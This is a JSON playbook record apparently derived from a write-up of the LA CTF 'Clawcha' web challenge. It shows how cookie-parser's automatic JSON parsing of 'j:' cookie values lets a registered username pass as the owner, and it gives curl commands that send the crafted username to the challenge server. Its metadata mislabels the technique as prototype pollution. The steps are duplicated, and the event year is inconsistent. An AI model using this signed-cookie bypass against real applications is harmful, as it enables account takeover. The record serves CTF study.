@@ -1,0 +1,332 @@
+{
+  "id": "hax1ng-lactf2026-5c0439eb428f",
+  "technique_id": "TECH-D88B2FE0E78FABB8",
+  "name": "Clawcha Writeup - LA CTF 2025",
+  "category": "web",
+  "schema_category": "web_exploitation",
+  "subcategory": "prototype_pollution",
+  "platform": "LACTF 2026",
+  "difficulty": "",
+  "os": "",
+  "services": [
+    "https"
+  ],
+  "technologies": [
+    "Express"
+  ],
+  "description": "Clawcha is a web challenge featuring a gacha claw machine game. You can register an account, log in, and try to grab prizes from the machine. One of those prizes is the flag - but there's a catch: the probability of getting it is 1e-15 (that's 0.000000000000001%). Unless... you're the owner. The owner account r2uwu2 has a 100% chance of grabbing the flag. So our goal is clear: somehow become the owner.",
+  "concept": "This is a classic case of type confusion through implicit parsing. The server validates that we registered as j:\"r2uwu2\" and signs that value. But a downstream library feature transforms it into something completely different (\"r2uwu2\"), bypassing the authentication logic. The fix would be to either: Disable JSON cookie parsing if you don't need it Validate the username format (reject anything starting with j:) Check the user exists AFTER all cookie transformations are complete Great challenge that really rewards digging into dependencies!",
+  "objective": "Reproduce the documented solution for Clawcha Writeup - LA CTF 2025 and recover the flag.",
+  "prerequisites": [],
+  "indicators": [
+    "Initial Recon",
+    "Initial Recon (command 2)",
+    "Initial Recon (command 3)",
+    "The Breakthrough"
+  ],
+  "flag_method": {
+    "method": "(\"maybe the real gacha was life\" - deep stuff from a claw machine challenge)",
+    "location": "Flag",
+    "format": "lactf{...}"
+  },
+  "lessons_learned": [
+    "Read the library source code - The vulnerability wasn't in the challenge code itself, but in how cookie-parser processes values 2.",
+    "Understand the full data flow - The signed cookie value goes through multiple transformations (unsign → JSON parse) before being used 3.",
+    "\"Solve locally first\" - Running the code locally let me trace exactly what was happening to my cookie values"
+  ],
+  "negative_results": [
+    "Prototype pollution - Blocked by the use of Map instead of plain objects",
+    "Timing attacks on password comparison - Didn't work even locally with zero network latency",
+    "Brute forcing the secret - Cookie signatures use HMAC-SHA256, not happening",
+    "Type confusion - All inputs are validated with typeof checks"
+  ],
+  "source": {
+    "repository": "hax1ng/LACTF2026",
+    "url": "https://github.com/hax1ng/LACTF2026/blob/53a87adf323c6e03326965f13b4286ea2867df82/web/clawcha/README.md",
+    "author": "hax1ng",
+    "license": "not stated",
+    "path": "web/clawcha/README.md",
+    "commit": "53a87adf323c6e03326965f13b4286ea2867df82",
+    "retrieved_at": "2026-11-27T06:42:01.191210+00:00",
+    "content_sha256": "11933d16c94a0d8a7931e34cba546fef15e05582a690d4d6299c2b93c938046e",
+    "usage_note": "Derived methodology from a public write-up; original prose remains under the source repository's terms.",
+    "playbook_sha256": "c2e54c7e9ab6f32afd2979055f8b21b5074b48658ae10de455326f74048ffe53",
+    "static_validation": {
+      "method": "static_parse_only",
+      "note": "Snippets were parsed by a local interpreter but not executed.",
+      "checked": 1,
+      "passed": 1,
+      "failed": 0,
+      "skipped": 5,
+      "failures": []
+    },
+    "extractor_version": "3",
+    "format": "markdown",
+    "source_urls": [
+      "https://github.com/hax1ng/LACTF2026/blob/53a87adf323c6e03326965f13b4286ea2867df82/web/clawcha/README.md"
+    ]
+  },
+  "source_urls": [
+    "https://github.com/hax1ng/LACTF2026/blob/53a87adf323c6e03326965f13b4286ea2867df82/web/clawcha/README.md"
+  ],
+  "source_repository": "hax1ng/LACTF2026",
+  "author": "hax1ng",
+  "license": "not stated",
+  "verification": {
+    "status": "imported",
+    "tested": false,
+    "notes": "Extracted from a public write-up; not independently executed. Static parse check: 1/1 snippets parsed; none executed.",
+    "evidence": "",
+    "updated_at": "2026-11-27T06:42:01.191280+00:00"
+  },
+  "validation_status": "unverified",
+  "validation_notes": "Extracted from a public write-up; not independently reproduced or executed in a challenge environment.",
+  "when": {
+    "signals": [
+      "Clawcha Writeup - LA CTF 2025",
+      "prototype_pollution",
+      "LACTF 2026"
+    ],
+    "services": [
+      "https"
+    ],
+    "os": ""
+  },
+  "steps": [
+    {
+      "id": "initial-recon",
+      "phase": "recon",
+      "title": "Initial Recon",
+      "action": "Looking at the source code (app.js), we see a pretty standard Express.js setup: So the owner's password equals the secret used to sign cookies. If we could crack that secret, we'd win. But it's randomly generated - no luck there. The /claw endpoint checks if you're the owner: And res.locals.user gets set by this middleware:",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "const secret = <REDACTED_SECRET> || crypto.randomBytes(16).toString('hex');\n\nconst users = new Map([\n  ['r2uwu2', {\n    username: 'r2uwu2',\n    password: <REDACTED_SECRET>,  // The owner's password is the same as the cookie signing secret!\n    owner: true,\n  }],\n]);\n\napp.use(cookieParser(secret));",
+      "language": "javascript",
+      "tool": "",
+      "expected": "we see a pretty standard Express.",
+      "next_step": "The Breakthrough",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "initial-recon-command-2",
+      "phase": "recon",
+      "title": "Initial Recon (command 2)",
+      "action": "Looking at the source code (app.js), we see a pretty standard Express.js setup: So the owner's password equals the secret used to sign cookies. If we could crack that secret, we'd win. But it's randomly generated - no luck there. The /claw endpoint checks if you're the owner: And res.locals.user gets set by this middleware:",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "app.post('/claw', (req, res) => {\n  const isOwner = res.locals.user?.owner ?? false;\n  const item = inventory.gacha(req.body.item);\n  const pulled = (item && (Math.random() < item.probability || isOwner))\n    ? item\n    : null;\n  // ...\n});",
+      "language": "javascript",
+      "tool": "",
+      "expected": "we see a pretty standard Express.",
+      "next_step": "The Breakthrough",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "initial-recon-command-3",
+      "phase": "recon",
+      "title": "Initial Recon (command 3)",
+      "action": "Looking at the source code (app.js), we see a pretty standard Express.js setup: So the owner's password equals the secret used to sign cookies. If we could crack that secret, we'd win. But it's randomly generated - no luck there. The /claw endpoint checks if you're the owner: And res.locals.user gets set by this middleware:",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "app.use((req, res, next) => {\n  if (typeof req.signedCookies.username === 'string') {\n    if (users.has(req.signedCookies.username)) {\n      res.locals.user = users.get(req.signedCookies.username);\n    }\n  }\n  next();\n});",
+      "language": "javascript",
+      "tool": "",
+      "expected": "we see a pretty standard Express.",
+      "next_step": "The Breakthrough",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "the-breakthrough",
+      "phase": "analysis",
+      "title": "The Breakthrough",
+      "action": "After staring at the code for way too long, I decided to read the cookie-parser library source code. And there it was: Wait... cookie-parser has a feature where any cookie value starting with j: gets automatically JSON-parsed?! This is processed AFTER the cookie signature is verified:",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "function JSONCookie (str) {\n  if (typeof str !== 'string' || str.substr(0, 2) !== 'j:') {\n    return undefined\n  }\n\n  try {\n    return JSON.parse(str.slice(2))\n  } catch (err) {\n    return undefined\n  }\n}",
+      "language": "javascript",
+      "tool": "",
+      "expected": "",
+      "next_step": "The Exploit",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "the-breakthrough-command-2",
+      "phase": "analysis",
+      "title": "The Breakthrough (command 2)",
+      "action": "After staring at the code for way too long, I decided to read the cookie-parser library source code. And there it was: Wait... cookie-parser has a feature where any cookie value starting with j: gets automatically JSON-parsed?! This is processed AFTER the cookie signature is verified:",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "req.signedCookies = signedCookies(req.cookies, secrets)\nreq.signedCookies = JSONCookies(req.signedCookies)  // <-- JSON parsing happens here!",
+      "language": "javascript",
+      "tool": "",
+      "expected": "",
+      "next_step": "The Exploit",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "the-exploit",
+      "phase": "exploitation",
+      "title": "The Exploit",
+      "action": "Note: On the actual challenge server, the simple j:\"r2uwu2\" was already taken by other players. I used j:\"r2uwu2\" (with trailing spaces) since JSON.parse is lenient with whitespace.",
+      "purpose": "",
+      "precondition": "",
+      "command": "# Register with our sneaky username\ncurl -c cookies.txt -X POST https://clawcha.chall.lac.tf/login \\\n  -H \"Content-Type: application/json\" \\\n  -d '{\"username\":\"j:\\\"r2uwu2\\\"\",\"password\":\"anything\"}'\n\n# Grab the flag\ncurl -b cookies.txt -X POST https://clawcha.chall.lac.tf/claw \\\n  -H \"Content-Type: application/json\" \\\n  -d '{\"item\":\"flag\"}'",
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "",
+      "next_step": "Flag",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "flag",
+      "phase": "flag_recovery",
+      "title": "Flag",
+      "action": "(\"maybe the real gacha was life\" - deep stuff from a claw machine challenge)\n\nDocumented artifact:\n<REDACTED_FLAG>",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "text",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "phases": [
+    {
+      "id": "initial-recon",
+      "phase": "recon",
+      "title": "Initial Recon",
+      "action": "Looking at the source code (app.js), we see a pretty standard Express.js setup: So the owner's password equals the secret used to sign cookies. If we could crack that secret, we'd win. But it's randomly generated - no luck there. The /claw endpoint checks if you're the owner: And res.locals.user gets set by this middleware:",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "const secret = <REDACTED_SECRET> || crypto.randomBytes(16).toString('hex');\n\nconst users = new Map([\n  ['r2uwu2', {\n    username: 'r2uwu2',\n    password: <REDACTED_SECRET>,  // The owner's password is the same as the cookie signing secret!\n    owner: true,\n  }],\n]);\n\napp.use(cookieParser(secret));",
+      "language": "javascript",
+      "tool": "",
+      "expected": "we see a pretty standard Express.",
+      "next_step": "The Breakthrough",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "initial-recon-command-2",
+      "phase": "recon",
+      "title": "Initial Recon (command 2)",
+      "action": "Looking at the source code (app.js), we see a pretty standard Express.js setup: So the owner's password equals the secret used to sign cookies. If we could crack that secret, we'd win. But it's randomly generated - no luck there. The /claw endpoint checks if you're the owner: And res.locals.user gets set by this middleware:",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "app.post('/claw', (req, res) => {\n  const isOwner = res.locals.user?.owner ?? false;\n  const item = inventory.gacha(req.body.item);\n  const pulled = (item && (Math.random() < item.probability || isOwner))\n    ? item\n    : null;\n  // ...\n});",
+      "language": "javascript",
+      "tool": "",
+      "expected": "we see a pretty standard Express.",
+      "next_step": "The Breakthrough",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "initial-recon-command-3",
+      "phase": "recon",
+      "title": "Initial Recon (command 3)",
+      "action": "Looking at the source code (app.js), we see a pretty standard Express.js setup: So the owner's password equals the secret used to sign cookies. If we could crack that secret, we'd win. But it's randomly generated - no luck there. The /claw endpoint checks if you're the owner: And res.locals.user gets set by this middleware:",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "app.use((req, res, next) => {\n  if (typeof req.signedCookies.username === 'string') {\n    if (users.has(req.signedCookies.username)) {\n      res.locals.user = users.get(req.signedCookies.username);\n    }\n  }\n  next();\n});",
+      "language": "javascript",
+      "tool": "",
+      "expected": "we see a pretty standard Express.",
+      "next_step": "The Breakthrough",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "the-breakthrough",
+      "phase": "analysis",
+      "title": "The Breakthrough",
+      "action": "After staring at the code for way too long, I decided to read the cookie-parser library source code. And there it was: Wait... cookie-parser has a feature where any cookie value starting with j: gets automatically JSON-parsed?! This is processed AFTER the cookie signature is verified:",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "function JSONCookie (str) {\n  if (typeof str !== 'string' || str.substr(0, 2) !== 'j:') {\n    return undefined\n  }\n\n  try {\n    return JSON.parse(str.slice(2))\n  } catch (err) {\n    return undefined\n  }\n}",
+      "language": "javascript",
+      "tool": "",
+      "expected": "",
+      "next_step": "The Exploit",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "the-breakthrough-command-2",
+      "phase": "analysis",
+      "title": "The Breakthrough (command 2)",
+      "action": "After staring at the code for way too long, I decided to read the cookie-parser library source code. And there it was: Wait... cookie-parser has a feature where any cookie value starting with j: gets automatically JSON-parsed?! This is processed AFTER the cookie signature is verified:",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "req.signedCookies = signedCookies(req.cookies, secrets)\nreq.signedCookies = JSONCookies(req.signedCookies)  // <-- JSON parsing happens here!",
+      "language": "javascript",
+      "tool": "",
+      "expected": "",
+      "next_step": "The Exploit",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "the-exploit",
+      "phase": "exploitation",
+      "title": "The Exploit",
+      "action": "Note: On the actual challenge server, the simple j:\"r2uwu2\" was already taken by other players. I used j:\"r2uwu2\" (with trailing spaces) since JSON.parse is lenient with whitespace.",
+      "purpose": "",
+      "precondition": "",
+      "command": "# Register with our sneaky username\ncurl -c cookies.txt -X POST https://clawcha.chall.lac.tf/login \\\n  -H \"Content-Type: application/json\" \\\n  -d '{\"username\":\"j:\\\"r2uwu2\\\"\",\"password\":\"anything\"}'\n\n# Grab the flag\ncurl -b cookies.txt -X POST https://clawcha.chall.lac.tf/claw \\\n  -H \"Content-Type: application/json\" \\\n  -d '{\"item\":\"flag\"}'",
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "",
+      "next_step": "Flag",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "flag",
+      "phase": "flag_recovery",
+      "title": "Flag",
+      "action": "(\"maybe the real gacha was life\" - deep stuff from a claw machine challenge)\n\nDocumented artifact:\n<REDACTED_FLAG>",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "text",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "tools": [
+    "curl"
+  ],
+  "playbook_type": "challenge",
+  "success_count": 0,
+  "failure_count": 0,
+  "pending_review": [],
+  "created_at": "2026-11-27T06:42:02.681302+00:00",
+  "updated_at": "2026-11-27T06:42:02.681324+00:00"
+}
